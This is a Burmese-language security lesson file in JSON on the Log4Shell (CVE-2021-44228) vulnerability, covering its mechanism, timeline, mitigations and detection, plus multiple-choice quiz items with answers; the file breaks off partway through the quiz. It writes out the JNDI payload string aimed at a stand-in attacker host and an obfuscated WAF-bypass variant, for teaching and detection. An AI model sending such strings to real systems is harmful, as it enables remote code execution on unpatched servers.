@@ -1,0 +1,454 @@
+{
+ "week": 51,
+ "title": "Log4Shell: One Logging Library, the Whole Internet Patching at Once",
+ "subtitle": "Log ရေးတဲ့ library တစ်ခုထဲက အပေါက်က ကမ္ဘာတစ်ဝှမ်း server တွေကို ဖွင့်ပေးလိုက်တယ်",
+ "sourceType": "famous",
+ "sourceName": "Apache Software Foundation — Apache Log4j CVEs advisory (December 2021)",
+ "sourceUrl": "https://news.apache.org/foundation/entry/apache-log4j-cves",
+ "complexity": "Medium",
+ "summary": "၂၀၂၁ December မှာ Java logging library Apache Log4j 2 ထဲက CVE-2021-44228 (Log4Shell) ကို ထုတ်ပြန်ခဲ့တယ် — CVSS 10.0 အပြည့် ရတဲ့ vulnerability ပဲ။ Attacker က log ထဲ ရောက်သွားမယ့် စာသားတစ်ခုကို ပို့ရုံနဲ့ server ပေါ်မှာ ကိုယ့် code ကို run စေနိုင်တယ်၊ authentication တောင် မလိုဘူး။ Log4j က နေရာတိုင်းမှာ ပါနေလို့ ကမ္ဘာတစ်ဝှမ်းက team တွေက ရက်ပိုင်းအတွင်း ကိုယ့်စနစ်ထဲမှာ Log4j ဘယ်နေရာမှာ ပါနေလဲ ရှာပြီး patch လုပ်တဲ့ ပြိုင်ပွဲ ဖြစ်သွားခဲ့တယ်။",
+ "sections": [
+  {
+   "heading": "What Happened",
+   "body": [
+    "Apache Log4j 2 က Java application တွေ log ရေးဖို့ သုံးတဲ့ library ပဲ။ Log ရေးတာက ရိုးရှင်းတဲ့ အလုပ်လို့ ထင်ရပေမယ့် Log4j 2 မှာ \"lookup\" ဆိုတဲ့ feature ရှိတယ် — log message ထဲမှာ ${...} ပုံစံ ပါလာရင် Log4j က အဲဒါကို တန်ဖိုးနဲ့ အစားထိုးပေးတယ်။ ဥပမာ ${env:HOME} ဆိုရင် environment variable တန်ဖိုး ထည့်ပေးတယ်။ ပြဿနာက lookup အမျိုးအစားတွေထဲမှာ JNDI lookup ပါတာပဲ — ${jndi:ldap://attacker.example/x} လို စာသားပါလာရင် Log4j က attacker ရဲ့ LDAP server ကို ဆက်သွယ်ပြီး အဲဒီကနေ Java class ကို ဆွဲယူကာ server ပေါ်မှာ run စေနိုင်တယ်။",
+    "ဒါက ဘာကြောင့် ကြောက်စရာ ကောင်းတာလဲဆိုတော့ attacker က လုပ်ရမှာက log ထဲ ရောက်သွားမယ့် နေရာတစ်ခုခုမှာ အဲဒီ စာသားကို ထည့်ပို့ရုံပဲ — HTTP header (User-Agent)၊ username field၊ URL parameter၊ ဘယ်နေရာမဆို။ Server က အဲဒါကို log ရေးလိုက်တာနဲ့ code execution ဖြစ်သွားတယ်။ Login ဝင်စရာ မလိုဘူး၊ user က နှိပ်စရာ မလိုဘူး။ CVSS score 10.0 ဆိုတာ အမြင့်ဆုံး အဆင့်ပဲ — network ကနေ၊ authentication မလိုဘဲ၊ user interaction မလိုဘဲ code run နိုင်တယ်လို့ ဆိုလိုတာ။",
+    "ပိုဆိုးတာက Log4j က ဘယ်နေရာမှာ ပါနေလဲ ဆိုတာပဲ။ ကိုယ်တိုင် တိုက်ရိုက် သုံးထားတာ မဟုတ်ရင်တောင် သုံးထားတဲ့ framework၊ product၊ vendor software ထဲမှာ transitive dependency အဖြစ် ပါနေနိုင်တယ်။ Team အများကြီးက \"ငါတို့ Log4j သုံးလား\" ဆိုတဲ့ မေးခွန်းကိုတောင် ချက်ချင်း မဖြေနိုင်ခဲ့ဘူး။ Vulnerability က log4j-core JAR မှာပဲ ရှိပြီး log4j-api သက်သက် သုံးရင် မထိဘူး၊ Log4j 1.x မှာလည်း ဒီ lookup feature မရှိလို့ မထိဘူး — ဒါပေမယ့် ဒီအသေးစိတ်ကို စစ်ဖို့ကိုက အလုပ်ကြီးတစ်ခု ဖြစ်ခဲ့တယ်။"
+   ]
+  },
+  {
+   "heading": "Timeline",
+   "body": [
+    "2021 November 24 — Alibaba Cloud Security team က Chen Zhaojun က vulnerability ကို Apache Software Foundation (ASF) ကို သီးသန့် အကြောင်းကြားတယ်။",
+    "2021 December 1 ခန့် — နောက်ပိုင်း စစ်ဆေးချက်တွေအရ public disclosure မတိုင်ခင်ကတည်းက စမ်းသပ် exploitation အနည်းငယ် ရှိနေခဲ့တယ်လို့ သိရတယ်။",
+    "2021 December 9 — Vulnerability က public ဖြစ်သွားပြီး proof-of-concept က ပျံ့နှံ့သွားတယ်။ နာရီပိုင်းအတွင်း internet တစ်ဝှမ်း scanning စတင်တယ်။",
+    "2021 December 10 — ASF က Log4j 2.15.0 ကို ထုတ်ပြီး CVE-2021-44228 ကို public လုပ်တယ်။ CISA က Known Exploited Vulnerabilities catalog ထဲ ထည့်တယ်။ ထိခိုက်တဲ့ version က 2.0-beta9 ကနေ 2.14.1 အထိ။",
+    "2021 December 13 — 2.15.0 fix က non-default configuration တချို့မှာ မပြည့်စုံဘူးဆိုတာ တွေ့ပြီး (CVE-2021-45046) 2.16.0 ထုတ်တယ် — message lookup တွေကို ဖယ်ရှားပြီး JNDI ကို default ပိတ်လိုက်တယ်။",
+    "2021 December 17–18 ခန့် — Recursive lookup ကြောင့် denial of service ဖြစ်နိုင်တဲ့ CVE-2021-45105 အတွက် 2.17.0 ထုတ်တယ်။",
+    "2021 December 27–28 — JDBC Appender ဆိုင်ရာ CVE-2021-44832 အတွက် 2.17.1 ထုတ်တယ်။ ဒါက December 2021 CVE လေးခုလုံးကို ပိတ်တဲ့ version ပဲ (Java 8+ အတွက်)။",
+    "2022 July — US Cyber Safety Review Board က Log4j ဖြစ်ရပ်အပေါ် review report ထုတ်ပြန်တယ်။"
+   ]
+  },
+  {
+   "heading": "How to Approach",
+   "body": [
+    "ဒီ case ကို security engineer တစ်ယောက်လို ဖတ်ပါ။ ပထမ မေးခွန်းက mechanism ပဲ — log message ထဲက စာသားက ဘယ်လို code execution ဖြစ်သွားတာလဲ။ အဖြေက \"data ကို code အဖြစ် အဓိပ္ပာယ်ကောက်ယူတာ\" ပဲ။ Log message က data ဖြစ်သင့်တယ်၊ ဒါပေမယ့် lookup feature က data ထဲက pattern ကို instruction အဖြစ် လုပ်ဆောင်တယ်။ SQL injection၊ XSS တို့နဲ့ အရင်းအမြစ် အတူတူပဲ — untrusted input ကို interpreter တစ်ခုဆီ ရောက်သွားတာ။ ပုံစံက မတူပေမယ့် principle က အတူတူပဲ။",
+    "ဒုတိယ မေးခွန်းက blast radius ပဲ — ကိုယ့်စနစ်ထဲမှာ Log4j ဘယ်နေရာတွေမှာ ရှိနေလဲ။ ဒါက Week 51 ရဲ့ least-privilege audit နဲ့ တိုက်ရိုက် ဆက်စပ်တယ် — ကိုယ့်စနစ်ထဲမှာ ဘာတွေ run နေလဲ၊ ဘာ dependency တွေ ပါနေလဲ မသိရင် incident ဖြစ်တဲ့အခါ ရှာရတာ အချိန်ကုန်တယ်။ Software bill of materials (SBOM) ဆိုတာ ဒီအတွက် ရှိတာပဲ — dependency စာရင်းကို ကြိုတင် သိထားတာ။",
+    "တတိယက အချိန် ပြိုင်ပွဲပဲ။ Disclosure ဖြစ်တာနဲ့ scanning က နာရီပိုင်းအတွင်း စတယ်။ Patch လုပ်ဖို့ ရက်ပေါင်းများစွာ စောင့်နေရင် အဲဒီ ကြားချိန်မှာ attacker က ဝင်ပြီးသား ဖြစ်နိုင်တယ်။ ဒါကြောင့် incident response မှာ \"patch လုပ်ပြီးပြီ\" တင် မလုံလောက်ဘူး — \"patch မလုပ်ခင် ဝင်ခံရပြီးပြီလား\" ကိုပါ စစ်ရမယ်။ Log ထဲမှာ ${jndi: pattern ရှာတာ၊ app server ကနေ မမျှော်လင့်တဲ့ outbound LDAP/RMI/DNS connection တွေ ရှိခဲ့လား စစ်တာတွေက ဒီအတွက်ပဲ။"
+   ]
+  },
+  {
+   "heading": "Study and Investigate",
+   "body": [
+    "Mechanism ကို အဆင့်ဆင့် လေ့လာပါ။ (၁) Attacker က ${jndi:ldap://attacker.example/x} ပါတဲ့ request ပို့တယ်။ (၂) Application က အဲဒီ စာသား (ဥပမာ User-Agent header) ကို log ရေးတယ်။ (၃) Log4j က message lookup substitution လုပ်ပြီး jndi lookup ကို တွေ့တယ်။ (၄) Log4j က attacker ရဲ့ LDAP server ကို ဆက်သွယ်တယ်။ (၅) LDAP server က remote Java class ကို ညွှန်ပြပြီး JVM က အဲဒီ class ကို load လုပ်ကာ run တယ်။ (၆) Attacker ရဲ့ code က application ရဲ့ permission နဲ့ run နေပြီ။ အဆင့်တိုင်းက သူ့နေရာနဲ့သူ \"feature\" အဖြစ် design လုပ်ထားတာပဲ — lookup က အသုံးဝင်တဲ့ feature၊ JNDI က Java ရဲ့ စံနှုန်း API၊ remote class loading က Java ရဲ့ စွမ်းရည်။ ပေါင်းလိုက်တော့ vulnerability ဖြစ်သွားတာ။",
+    "ထိခိုက်တဲ့ version အတိုင်းအတာကို မှတ်ပါ — log4j-core 2.0-beta9 ကနေ 2.14.1 အထိ။ Log4j 1.x မှာ lookup feature မရှိလို့ ဒီ CVE မထိဘူး (တခြား configuration နဲ့ ထိနိုင်တာတွေ သီးခြား ရှိပေမယ့်)။ log4j-api သက်သက်လည်း မထိဘူး — core JAR မှာပဲ ရှိတာ။ ဒီလို အသေးစိတ် သိတာက incident အချိန်မှာ \"ငါတို့ ထိလား\" ဆိုတဲ့ မေးခွန်းကို မြန်မြန် ဖြေနိုင်စေတယ်။",
+    "Fix အဆင့်ဆင့်ကိုလည်း လေ့လာပါ။ 2.15.0 က message lookup ကို default ပိတ်ပြီး JNDI ကို ကန့်သတ်ခဲ့ပေမယ့် non-default configuration (Thread Context lookup သုံးတဲ့ Pattern Layout) မှာ bypass ရှိနေခဲ့တယ် — CVE-2021-45046။ 2.16.0 က message lookup ကို လုံးဝ ဖယ်ရှားပြီး JNDI ကို default ပိတ်လိုက်တယ်။ နောက်ထပ် CVE နှစ်ခု (45105 DoS၊ 44832 JDBC Appender) ကို 2.17.0 နဲ့ 2.17.1 မှာ ပိတ်ခဲ့တယ်။ သင်ခန်းစာက — ပထမ patch က နောက်ဆုံး patch မဟုတ်နိုင်ဘူး၊ advisory ကို ဆက်စောင့်ကြည့်ရမယ်။ Harry ရဲ့ သတိပေးချက်အတိုင်းပဲ — last-digit version bump တွေက security hotfix ဖြစ်တတ်လို့ patch ကို မြန်မြန် တင်သင့်တယ်၊ ပြီးတော့ dependency တွေကို ပုံမှန် ပြန် scan လုပ်ရမယ်၊ မနေ့က clean ဖြစ်တဲ့ code က ဒီနေ့ CVE အသစ်ကြောင့် unsafe ဖြစ်သွားနိုင်လို့ပဲ။"
+   ]
+  },
+  {
+   "heading": "Evaluate the Options",
+   "body": [
+    "Option A — ချက်ချင်း upgrade လုပ်တာ (2.17.1 ဒါမှမဟုတ် နောက်ပိုင်း)။ အကောင်းဆုံး အဖြေပဲ၊ ဒါပေမယ့် ကိုယ့်စနစ်ထဲမှာ Log4j ဘယ်နေရာမှာ ပါနေလဲ အရင် သိရမယ်။ Vendor product ထဲမှာ ပါနေရင် vendor ရဲ့ patch ကို စောင့်ရမယ်။ Upgrade က application ကို restart လုပ်ရပြီး compatibility စစ်ရမယ် — ဒါပေမယ့် CVSS 10.0 အတွက်တော့ ဒီကုန်ကျစရိတ်က တန်တယ်။",
+    "Option B — Mitigation/workaround သုံးတာ။ Upgrade မလုပ်နိုင်သေးရင် LOG4J_FORMAT_MSG_NO_LOOKUPS=true ထားတာ (2.10+ မှာပဲ အလုပ်ဖြစ်)၊ %m{nolookups} pattern သုံးတာ၊ ဒါမှမဟုတ် JndiLookup class ကို JAR ထဲက ဖယ်ထုတ်တာတွေ လုပ်လို့ရတယ်။ ဒါတွေက အချိန်ဝယ်ပေးရုံပဲ — version အလိုက် အလုပ်ဖြစ်တာ မတူဘူး၊ configuration မှားရင် ကာကွယ်မှု မရဘူး။ Workaround ကို ထာဝရ အဖြေလို့ မမှတ်ရဘူး။",
+    "Option C — Network အဆင့်မှာ ကာကွယ်တာ။ App server ကနေ outbound LDAP/RMI connection တွေကို firewall နဲ့ ပိတ်တာ၊ WAF မှာ ${jndi: pattern ကို block လုပ်တာ။ ဒါက defense-in-depth အနေနဲ့ ကောင်းတယ် — Week 51 ရဲ့ အဓိက အယူအဆပဲ။ ဒါပေမယ့် WAF pattern ကို obfuscation နဲ့ ကျော်လို့ရတယ် (${${lower:j}ndi:...} လို ပုံစံတွေ)၊ outbound ပိတ်တာကလည်း DNS exfiltration လို လမ်းကြောင်း အကုန်ကို မပိတ်နိုင်ဘူး။ တစ်ခုတည်းသော ကာကွယ်မှုအဖြစ် မလုံလောက်ဘူး။",
+    "Option D — ဘာမှ မလုပ်ဘဲ စောင့်ကြည့်တာ။ CVSS 10.0၊ public proof-of-concept ရှိ၊ mass scanning ဖြစ်နေတဲ့ အခြေအနေမှာ ဒါက ရွေးချယ်စရာ မဟုတ်ဘူး။ Internet-facing စနစ်ဆိုရင် နာရီပိုင်းအတွင်း scan ခံရမှာ သေချာတယ်။ \"ငါတို့ကို ဘယ်သူမှ မတိုက်ခိုက်လောက်ဘူး\" ဆိုတာ automated scanning ခေတ်မှာ အဓိပ္ပာယ် မရှိဘူး — scanner က လူ မဟုတ်ဘူး၊ IP range တစ်ခုလုံးကို စက်က စစ်နေတာ။"
+   ]
+  },
+  {
+   "heading": "The Solution",
+   "body": [
+    "လက်တွေ့မှာ team တွေက အဆင့်ဆင့် လုပ်ခဲ့ကြတယ်။ ပထမ inventory — ကိုယ့်စနစ်အားလုံးမှာ Log4j ဘယ်နေရာမှာ ပါနေလဲ ရှာတယ်။ Dependency tree စစ်တာ၊ server တွေပေါ်မှာ log4j-core JAR ရှာတာ၊ vendor တွေကို မေးတာ။ ဒီအဆင့်က အချိန်အကုန်ဆုံးပဲ ဖြစ်ခဲ့တယ်၊ ဘာကြောင့်လဲဆိုတော့ အများစုက dependency စာရင်း အဆင်သင့် မရှိခဲ့လို့ပဲ။",
+    "ဒုတိယ patch/mitigate — internet-facing စနစ်တွေကို အရင် ဦးစားပေးပြီး upgrade လုပ်တယ်၊ မလုပ်နိုင်သေးတာတွေကို workaround နဲ့ network block နဲ့ ကာကွယ်ထားတယ်။ Patch က 2.15.0 ကနေ 2.16.0၊ 2.17.0၊ 2.17.1 အထိ အဆင့်ဆင့် ထွက်လာလို့ team တွေက အကြိမ်ကြိမ် ပြန် patch လုပ်ခဲ့ရတယ် — ပထမ patch နဲ့ ရပ်လိုက်တဲ့ team တွေက နောက်ပိုင်း CVE တွေမှာ ထိခိုက်နေတုန်းပဲ။",
+    "တတိယ detection — patch လုပ်ပြီးရုံနဲ့ မပြီးဘူး။ Log တွေထဲမှာ ${jndi: pattern နဲ့ သူ့ရဲ့ obfuscated ပုံစံတွေ ရှာတယ်၊ app server တွေကနေ မမျှော်လင့်တဲ့ outbound connection တွေ ရှိခဲ့လား စစ်တယ်၊ Java process က shell child process တွေ spawn လုပ်ခဲ့လား ကြည့်တယ်။ ဝင်ခံရပြီးသားဆိုရင် patch က attacker ကို မထုတ်ပစ်ဘူး — credential rotate လုပ်တာ၊ စနစ် ပြန်ဆောက်တာ လိုလာမယ်။ Week 51 ရဲ့ response plan အစဉ်အတိုင်းပဲ — contain → preserve → rebuild → rotate → notify။",
+    "စတုတ္ထ long-term ပြင်ဆင်မှု — dependency scanning ကို CI/CD ထဲ ထည့်တာ၊ SBOM ထိန်းတာ၊ outbound network ကို default ပိတ်ထားပြီး လိုတာပဲ ဖွင့်တာ (egress filtering)၊ least-privilege နဲ့ application ကို run တာ။ Log4Shell က တစ်ခါတည်း ဖြစ်ရပ် မဟုတ်ဘူး — dependency vulnerability က ပုံမှန် ဖြစ်နေမှာ၊ စနစ်က အဲဒါကို ကိုင်တွယ်ဖို့ design လုပ်ထားရမယ်။"
+   ]
+  },
+  {
+   "heading": "Why This Solution",
+   "body": [
+    "နံပါတ်နဲ့ ကြည့်ရအောင်။ CVSS 10.0 ဆိုတာ တိုက်ခိုက်ဖို့ အလွယ်ဆုံးနဲ့ ထိခိုက်မှု အကြီးဆုံး ပေါင်းစပ်မှုပဲ။ Disclosure ကနေ mass scanning အထိ နာရီပိုင်းပဲ ကြာတယ်။ ဆိုလိုတာက patch လုပ်ဖို့ အချိန်ပြတင်းပေါက်က ရက်တွေ မဟုတ်ဘူး၊ နာရီတွေ။ Team တစ်ခုက inventory ရှာဖို့ ၂ ရက် ကြာရင် အဲဒီ ၂ ရက်လုံး internet-facing စနစ်တွေက ဖွင့်ထားသလို ဖြစ်နေမယ်။ ဒါကြောင့် inventory ကို incident မဖြစ်ခင်ကတည်းက အဆင်သင့် ထားရတာ — SBOM ရဲ့ တန်ဖိုးက ဒီမှာပဲ။",
+    "Defense-in-depth ရဲ့ တန်ဖိုးကို ဒီ case က ပြတယ်။ Patch တစ်ခုတည်းကို မှီခိုရင် 2.15.0 bypass လို အခြေအနေမှာ ကာကွယ်မှု ပျောက်သွားမယ်။ ဒါပေမယ့် egress filtering (outbound LDAP ပိတ်ထားတာ) ရှိရင် patch bypass ဖြစ်ရင်တောင် attacker ရဲ့ LDAP server ကို ဆက်သွယ်လို့ မရဘူး။ Least-privilege နဲ့ run ထားရင် code execution ဖြစ်ရင်တောင် ထိခိုက်မှု ကန့်သတ်ချက် ရှိမယ်။ အလွှာတစ်ခုချင်းက မပြည့်စုံပေမယ့် ပေါင်းလိုက်ရင် attacker က အလွှာအားလုံးကို တစ်ပြိုင်နက် ကျော်ရမယ်။ Week 51 ရဲ့ ခေါင်းစဉ်ကိုက \"Security in Depth\" ပဲ — ဒီ case က အဲဒီ အယူအဆရဲ့ အကောင်းဆုံး ဥပမာ။",
+    "Failure mode တွေ ကျန်သေးတယ်။ Vendor product ထဲက Log4j က ကိုယ်တိုင် patch လုပ်လို့ မရဘူး — vendor ကို စောင့်ရပြီး ကြားချိန်မှာ network ကာကွယ်မှုပဲ ရှိတယ်။ Obfuscated payload တွေက WAF pattern ကို ကျော်နိုင်တယ်။ Patch လုပ်ပြီးပေမယ့် အရင်က ဝင်ခံရပြီးသားဆိုရင် backdoor က ကျန်နေနိုင်တယ်။ ပြီးတော့ dependency tree နက်တဲ့ စနစ်တွေမှာ Log4j က ဘယ်နေရာမှာ ပုန်းနေလဲ လုံးဝ မတွေ့တာလည်း ဖြစ်နိုင်တယ်။ ဒါကြောင့် \"patch လုပ်ပြီးပြီ\" ဆိုတဲ့ ကြေညာချက်ကို သတိနဲ့ ပြောရပြီး detection ကို ဆက်လုပ်နေရမယ်။",
+    "ကုန်ကျစရိတ် ဘက်က ကြည့်ရင် — dependency scanning tool တွေ၊ SBOM ထိန်းတာတွေက ပုံမှန် ကုန်ကျစရိတ် ရှိတယ်။ ဒါပေမယ့် Log4Shell လို incident တစ်ခုမှာ team တစ်ခုလုံး ရက်ပေါင်းများစွာ emergency patch လုပ်ရတဲ့ ကုန်ကျစရိတ်၊ ဝင်ခံရရင် data breach ရဲ့ ကုန်ကျစရိတ်နဲ့ ယှဉ်ရင် ကြိုတင် ပြင်ဆင်မှုက အများကြီး သက်သာတယ်။ Harry ရဲ့ အယူအဆအတိုင်းပဲ — security ကို နောက်မှ ထည့်ရတဲ့ အရာ မဟုတ်ဘူး၊ design အချိန်ကတည်းက ထည့်ရမယ့် အရာပဲ။"
+   ]
+  },
+  {
+   "heading": "Root Cause and Lessons",
+   "body": [
+    "Root cause က အလွှာ နှစ်ခု ရှိတယ်။ နည်းပညာ အလွှာမှာ — log message လို untrusted data ကို lookup substitution နဲ့ အဓိပ္ပာယ်ကောက်ယူပြီး JNDI လို အစွမ်းထက်တဲ့ feature ကို အဲဒီ လမ်းကြောင်းကနေ ရောက်နိုင်အောင် လုပ်ထားတာ။ Data နဲ့ code ရဲ့ နယ်နိမိတ် ပျက်သွားတာပဲ။ စနစ် အလွှာမှာ — ကမ္ဘာတစ်ဝှမ်းက စနစ်တွေက ကိုယ့် dependency တွေကို ကိုယ်တိုင် မသိခဲ့တာ။ Library တစ်ခုက နေရာတိုင်းမှာ ပါနေပြီး ဘယ်သူမှ စာရင်း မထားခဲ့ဘူး။",
+    "သင်ခန်းစာ တစ်ခု — dependency က ကိုယ့် code ပဲ။ ကိုယ်မရေးထားပေမယ့် ကိုယ့် server ပေါ်မှာ run နေပြီး ကိုယ့် permission နဲ့ အလုပ်လုပ်နေတယ်။ Dependency တစ်ခုချင်းက attack surface ပဲ။ Harry ရဲ့ Pegasus ဆောင်းပါးမှာလည်း ဒီအချက်ပဲ — မသုံးတဲ့ legacy code ကတောင် attack surface ဖြစ်နေတယ်။ မလိုတဲ့ dependency ကို ဖယ်ပါ၊ လိုတဲ့ dependency ကို စာရင်းထားပြီး scan လုပ်ပါ။",
+    "သင်ခန်းစာ နှစ်ခု — feature ရဲ့ အစွမ်းနဲ့ အန္တရာယ်က အချိုးကျတယ်။ JNDI lookup က အသုံးဝင်တဲ့ feature ဖြစ်လို့ ထည့်ခဲ့တာပဲ၊ ဒါပေမယ့် log message ကနေ network connection ဖွင့်ပြီး remote code load လုပ်နိုင်တဲ့ အစွမ်းက logging library တစ်ခုအတွက် အလွန်အကျွံ ဖြစ်နေတယ်။ Least-privilege principle က user account အတွက်တင် မဟုတ်ဘူး၊ feature အတွက်လည်း မှန်တယ် — အလုပ်တစ်ခုအတွက် လိုအပ်တဲ့ အစွမ်းထက် ပိုမပေးနဲ့။",
+    "သင်ခန်းစာ သုံးခု — patch က ပြိုင်ပွဲပဲ၊ ပြင်ဆင်ထားသူက နိုင်တယ်။ Inventory အဆင်သင့် ရှိတဲ့ team က နာရီပိုင်းအတွင်း patch လုပ်နိုင်ပြီး မရှိတဲ့ team က ရက်ပေါင်းများစွာ ရှာနေရတယ်။ Incident response plan၊ dependency စာရင်း၊ egress filtering၊ least-privilege — ဒါတွေက incident နေ့မှာ ဆောက်လို့ မရဘူး၊ ကြိုဆောက်ထားရမယ်။"
+   ]
+  },
+  {
+   "heading": "What Would Harry Ask?",
+   "body": [
+    "\"မင်းစနစ်ထဲမှာ ဘာ dependency တွေ ပါနေလဲ၊ စာရင်း ပြနိုင်လား?\" — Inventory မရှိရင် incident အချိန်မှာ ရှာရတာက အချိန်အကုန်ဆုံးနဲ့ အန္တရာယ်အကြီးဆုံး အဆင့်ပဲ။ SBOM က ဒီအတွက်။",
+    "\"Untrusted input က ဘယ် interpreter တွေဆီ ရောက်နိုင်လဲ?\" — SQL၊ shell၊ template engine၊ log lookup — data က code ဖြစ်သွားနိုင်တဲ့ နေရာတိုင်းက injection အန္တရာယ်ပဲ။",
+    "\"Application က ဘာ permission နဲ့ run နေလဲ၊ outbound network က ဘယ်လောက် ဖွင့်ထားလဲ?\" — Code execution ဖြစ်ရင်တောင် ထိခိုက်မှုကို ကန့်သတ်ထားနိုင်လား ဆိုတာ defense-in-depth ရဲ့ စမ်းသပ်ချက်ပဲ။",
+    "\"Patch ကို ဘယ်လောက် မြန်မြန် တင်နိုင်လဲ၊ စမ်းသပ်ပြီးသားလား?\" — Emergency patch လုပ်ရတဲ့ အချိန်မှာ deploy လုပ်ငန်းစဉ် မရှိရင် patch ကိုယ်တိုင်က incident ဖြစ်သွားမယ်။ CI/CD နဲ့ rollback လမ်းကြောင်း ကြိုရှိရမယ်။",
+    "\"Patch လုပ်ပြီးရင် ဝင်ခံရပြီးသားလား ဆိုတာ ဘယ်လို စစ်မလဲ?\" — Patch က အပေါက်ကို ပိတ်ရုံပဲ၊ အရင်က ဝင်ထားတဲ့ attacker ကို မထုတ်ပစ်ဘူး။ Detection က patch နဲ့ တွဲရမယ်။"
+   ]
+  },
+  {
+   "heading": "In Your World",
+   "body": [
+    "William ရဲ့ စနစ်တွေမှာ Java/Log4j တိုက်ရိုက် မရှိပေမယ့် principle တွေက အတူတူပဲ။ Safe Route VPN ရဲ့ Singapore VPS ပေါ်မှာ run နေတဲ့ panel (3x-ui/Xray)၊ subscription service၊ Cloudflare Workers backend — ဒါတွေရဲ့ dependency တွေကို စာရင်းထားပြီး update ကို ပုံမှန် စစ်ပါ။ Panel software မှာ vulnerability ထွက်လာရင် \"ငါ့ version က ထိလား\" ဆိုတာ ချက်ချင်း ဖြေနိုင်ရမယ်။ Outbound network ကိုလည်း စဉ်းစားပါ — VPS က ဘယ် outbound connection တွေ တကယ် လိုအပ်လဲ၊ မလိုတာတွေ ပိတ်ထားလို့ ရလား။",
+    "School system မှာလည်း အလားတူပဲ — Apps Script၊ Sheets၊ n8n workflow တွေရဲ့ dependency နဲ့ permission တွေကို audit လုပ်ပါ။ n8n workflow တစ်ခုက ဘာ credential တွေ ကိုင်ထားလဲ၊ ဘယ်သူက access ရလဲ။ Least-privilege က ဒီမှာလည်း အလုပ်ဖြစ်တယ် — workflow တစ်ခုကို လိုအပ်တဲ့ permission ပဲ ပေးပါ။",
+    "လက်တွေ့ လုပ်စရာ စာရင်းအနေနဲ့ — (၁) ကိုယ့် server တွေပေါ်မှာ run နေတဲ့ software နဲ့ version စာရင်း ထားပါ။ (၂) Security update ကို ပုံမှန် စစ်ပြီး မြန်မြန် တင်တဲ့ အလေ့အထ လုပ်ပါ။ (၃) SSH key-only၊ firewall မှာ လိုတဲ့ port ပဲ ဖွင့်၊ 2FA ဖွင့်ထားပါ (Week 51 checklist အတိုင်း)။ (၄) Log တွေကို ကြည့်တဲ့ အလေ့အထ လုပ်ပါ — မသိတဲ့ process၊ မမျှော်လင့်တဲ့ outbound connection ကို မြင်နိုင်ဖို့။ (၅) Incident response plan ကို စာနဲ့ ရေးထားပါ — contain → preserve → rebuild → rotate → notify။ Log4Shell လို ဖြစ်ရပ်က ကိုယ့်ဆီ ရောက်လာတဲ့အခါ ပြင်ဆင်ထားသူက နာရီပိုင်းနဲ့ ပြီးပြီး မပြင်ဆင်ထားသူက ရက်ပေါင်းများစွာ ဒုက္ခရောက်မယ်။"
+   ]
+  }
+ ],
+ "tests": [
+  {
+   "id": "q1",
+   "type": "mcq",
+   "topic": "Log4Shell CVE",
+   "question": "Log4Shell ရဲ့ CVE နံပါတ်နဲ့ CVSS score က?",
+   "options": [
+    "CVE-2021-44228, CVSS 5.0",
+    "CVE-2020-44228, CVSS 10.0",
+    "CVE-2021-44228, CVSS 10.0",
+    "CVE-2021-45046, CVSS 10.0"
+   ],
+   "answer": 2,
+   "explain": "Log4Shell က CVE-2021-44228 ဖြစ်ပြီး CVSS 10.0 အပြည့် ရတယ်။ CVE-2021-45046 က နောက်ပိုင်း 2.15.0 fix မပြည့်စုံမှုအတွက် CVE ပဲ။"
+  },
+  {
+   "id": "q2",
+   "type": "mcq",
+   "topic": "Mechanism",
+   "question": "Log4Shell ဘယ်လို အလုပ်လုပ်သလဲ?",
+   "options": [
+    "Log message ထဲက ${jndi:ldap://...} စာသားက JNDI lookup ကို trigger လုပ်ပြီး remote code load စေတာ",
+    "Disk ပြည့်စေတာ",
+    "DNS ကို အဆိပ်ခတ်တာ",
+    "Password ခန့်မှန်းတာ"
+   ],
+   "answer": 0,
+   "explain": "Log4j ရဲ့ lookup substitution က message ထဲက pattern ကို instruction အဖြစ် လုပ်ဆောင်တယ်။ JNDI lookup က attacker ရဲ့ LDAP server ကနေ Java class ကို ဆွဲယူပြီး run စေတယ်။"
+  },
+  {
+   "id": "q3",
+   "type": "mcq",
+   "topic": "Affected versions",
+   "question": "ထိခိုက်တဲ့ Log4j version အတိုင်းအတာက?",
+   "options": [
+    "log4j-api သက်သက်",
+    "Log4j 1.x အားလုံး",
+    "2.17.1 နဲ့ နောက်ပိုင်း",
+    "log4j-core 2.0-beta9 ကနေ 2.14.1 အထိ"
+   ],
+   "answer": 3,
+   "explain": "Vulnerability က log4j-core 2.0-beta9–2.14.1 မှာ ရှိတယ်။ Log4j 1.x မှာ lookup feature မရှိလို့ ဒီ CVE မထိဘူး၊ log4j-api သက်သက်လည်း မထိဘူး။"
+  },
+  {
+   "id": "q4",
+   "type": "mcq",
+   "topic": "Attack requirements",
+   "question": "Attacker က Log4Shell ကို သုံးဖို့ ဘာလိုအပ်သလဲ?",
+   "options": [
+    "Admin password",
+    "Log ထဲ ရောက်သွားမယ့် စာသားတစ်ခု ပို့နိုင်ရုံ (ဥပမာ HTTP header)၊ authentication မလိုဘူး",
+    "Physical access",
+    "User က link နှိပ်ဖို့"
+   ],
+   "answer": 1,
+   "explain": "ဒါက CVSS 10.0 ဖြစ်ရတဲ့ အကြောင်းပဲ — network ကနေ၊ authentication မလိုဘဲ၊ user interaction မလိုဘဲ code execution ရတယ်။"
+  },
+  {
+   "id": "q5",
+   "type": "mcq",
+   "topic": "Disclosure timeline",
+   "question": "Vulnerability ကို ASF ကို ပထမဆုံး အကြောင်းကြားခဲ့တာက ဘယ်သူလဲ၊ ဘယ်တော့လဲ?",
+   "options": [
+    "2022 January, Discord",
+    "2021 December 9, attacker တစ်ယောက်",
+    "2021 December 10, CISA",
+    "2021 November 24, Alibaba Cloud Security team က Chen Zhaojun"
+   ],
+   "answer": 3,
+   "explain": "Chen Zhaojun က 2021 November 24 မှာ ASF ကို သီးသန့် အကြောင်းကြားခဲ့တယ်။ December 9–10 မှာ public ဖြစ်ပြီး mass scanning စခဲ့တယ်။"
+  },
+  {
+   "id": "q6",
+   "type": "mcq",
+   "topic": "First fix incomplete",
+   "question": "2.15.0 patch နဲ့ ရပ်လိုက်တာ ဘာကြောင့် မလုံလောက်တာလဲ?",
+   "options": [
+    "License ပြဿနာ ရှိလို့",
+    "2.15.0 က နှေးလို့",
+    "Non-default configuration တချို့မှာ bypass ရှိနေပြီး CVE-2021-45046 ဖြစ်လာလို့",
+    "2.15.0 က Java 8 မထောက်ပံ့လို့"
+   ],
+   "answer": 2,
